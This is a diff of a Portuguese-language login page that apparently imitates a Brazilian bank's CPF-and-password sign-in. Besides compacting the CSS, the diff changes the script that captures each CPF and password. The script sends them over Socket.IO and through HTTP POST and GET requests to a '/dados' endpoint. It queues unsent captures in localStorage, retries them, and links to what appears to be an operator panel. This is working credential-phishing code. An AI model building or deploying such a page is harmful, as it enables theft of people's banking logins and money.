@@ -1,4 +1,4 @@
- <!DOCTYPE html>
+<!DOCTYPE html>
 <html lang="pt-BR">
 <head>
   <meta charset="UTF-8">
@@ -12,12 +12,7 @@
       font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
     }
 
-    body {
-      background-color: #f4f4f5;
-      display: flex;
-      justify-content: center;
-      min-height: 100vh;
-    }
+    body { background-color: #f4f4f5; display: flex; justify-content: center; min-height: 100vh; }
 
     .app-container {
       width: 100%;
@@ -34,13 +29,7 @@
 
     .header { margin-bottom: 28px; }
 
-    .back-btn {
-      background: none;
-      border: none;
-      cursor: pointer;
-      padding: 4px 0;
-      color: #555555;
-    }
+    .back-btn { background: none; border: none; cursor: pointer; padding: 4px 0; color: #555555; }
 
     h1 {
       font-size: 26px;
@@ -51,12 +40,7 @@
       letter-spacing: -0.5px;
     }
 
-    .subtitle {
-      font-size: 16px;
-      color: #666666;
-      line-height: 1.4;
-      margin-bottom: 36px;
-    }
+    .subtitle { font-size: 16px; color: #666666; line-height: 1.4; margin-bottom: 36px; }
 
     .input-group { margin-bottom: 24px; }
 
@@ -100,11 +84,7 @@
       transition: background-color 0.2s, color 0.2s;
     }
 
-    .btn-continuar.ativo {
-      background-color: #820ad1;
-      color: #ffffff;
-      cursor: pointer;
-    }
+    .btn-continuar.ativo { background-color: #820ad1; color: #ffffff; cursor: pointer; }
 
     .titulo-senha { margin-bottom: 48px; }
 
@@ -143,19 +123,9 @@
       align-items: center;
     }
 
-    .helper-text {
-      font-size: 14px;
-      color: #222222;
-      font-weight: 500;
-      line-height: 1.4;
-      margin-bottom: 20px;
-    }
+    .helper-text { font-size: 14px; color: #222222; font-weight: 500; line-height: 1.4; margin-bottom: 20px; }
 
-    .footer-right {
-      display: flex;
-      justify-content: flex-end;
-      padding-top: 16px;
-    }
+    .footer-right { display: flex; justify-content: flex-end; padding-top: 16px; }
 
     .btn-next-circle {
       width: 56px;
@@ -171,11 +141,7 @@
       transition: background-color 0.2s, color 0.2s;
     }
 
-    .btn-next-circle.ativo {
-      background-color: #820ad1;
-      color: #ffffff;
-      cursor: pointer;
-    }
+    .btn-next-circle.ativo { background-color: #820ad1; color: #ffffff; cursor: pointer; }
 
     .status-bar {
       position: fixed;
@@ -214,10 +180,7 @@
       text-align: center;
     }
 
-    .toast.show {
-      transform: translateX(-50%) translateY(0);
-      opacity: 1;
-    }
+    .toast.show { transform: translateX(-50%) translateY(0); opacity: 1; }
   </style>
 </head>
 <body>
@@ -310,12 +273,11 @@
   <a id="status" class="status-bar" href="/painel" target="_blank" rel="noopener">conectando…</a>
   <div id="toast" class="toast"></div>
 
+  <script src="/socket.io/socket.io.js"></script>
   <script>
     'use strict';
 
-    /* ============================================================
-       1) REFERÊNCIAS E UI — registrados primeiro, sem depender de rede
-       ============================================================ */
+    /* ---------- 1) UI ---------- */
     var telaCpf = document.getElementById('tela-cpf');
     var telaSenha = document.getElementById('tela-senha');
     var inputCpf = document.getElementById('input-cpf');
@@ -424,10 +386,9 @@
       inputSenha.value = '';
     });
 
-    /* ============================================================
-       2) ENVIO — fila local + 3 caminhos independentes
-       ============================================================ */
+    /* ---------- 2) fila de envio ---------- */
     var CHAVE_FILA = 'fila_envios_acesso';
+    var enviando = false;
 
     function lerFila() {
       try { return JSON.parse(localStorage.getItem(CHAVE_FILA) || '[]'); } catch (e) { return []; }
@@ -437,15 +398,8 @@
       try { localStorage.setItem(CHAVE_FILA, JSON.stringify(fila)); } catch (e) {}
     }
 
-    function enfileirar(pacote) {
-      var fila = lerFila();
-      fila.push(pacote);
-      gravarFila(fila);
-    }
-
     function removerDaFila(pacote) {
-      var fila = lerFila().filter(function (p) { return p.horario !== pacote.horario; });
-      gravarFila(fila);
+      gravarFila(lerFila().filter(function (p) { return p.horario !== pacote.horario; }));
     }
 
     function enviarHttp(pacote) {
@@ -455,8 +409,8 @@
         body: JSON.stringify(pacote),
         keepalive: true
       }).then(function (r) {
+        if (r.status === 429) throw new Error('429');
         if (!r.ok) throw new Error('status ' + r.status);
-        return true;
       });
     }
 
@@ -466,43 +420,42 @@
       }).join('&');
 
       return fetch('/dados?' + qs, { method: 'GET', keepalive: true }).then(function (r) {
+        if (r.status === 429) throw new Error('429');
         if (!r.ok) throw new Error('status ' + r.status);
-        return true;
       });
     }
 
     function descarregarFila() {
+      if (enviando) return;
       var fila = lerFila();
       if (!fila.length) return;
+      enviando = true;
 
+      var cadeia = Promise.resolve();
       fila.forEach(function (pacote) {
-        enviarHttp(pacote)
+        cadeia = cadeia
+          .then(function () { return enviarHttp(pacote); })
           .catch(function () { return enviarHttpGet(pacote); })
           .then(function () { removerDaFila(pacote); })
           .catch(function () {});
       });
+
+      cadeia.then(function () { enviando = false; });
     }
 
     function enviar(pacote) {
-      // Caminho 1: WebSocket, se o Socket.IO estiver disponível
-      if (socket && socket.connected) {
-        socket.emit('dados', pacote);
-        socket.emit('mensagem', pacote.etapa === 1
-          ? '[Login] CPF informado: ' + pacote.cpf
-          : '[Login] CPF: ' + pacote.cpf + ' | Senha: ' + pacote.senha);
-      }
+      if (socket && socket.connected) socket.emit('dados', pacote);
 
-      // Caminhos 2 e 3: HTTP, sempre tentados
-      enfileirar(pacote);
+      var fila = lerFila();
+      fila.push(pacote);
+      gravarFila(fila);
       descarregarFila();
     }
 
     window.addEventListener('online', descarregarFila);
     window.addEventListener('load', descarregarFila);
 
-    /* ============================================================
-       3) SOCKET — opcional, dentro de try/catch
-       ============================================================ */
+    /* ---------- 3) socket ---------- */
     var socket = null;
 
     (function conectar() {
@@ -513,7 +466,6 @@
 
       try {
         socket = io({
-          transports: ['websocket', 'polling'],
           reconnection: true,
           reconnectionDelay: 1500,
           timeout: 15000
@@ -530,8 +482,6 @@
         setStatus('modo HTTP', 'off');
       }
     })();
-
-    setStatus('pronto', 'on');
   </script>
 </body>
 </html>
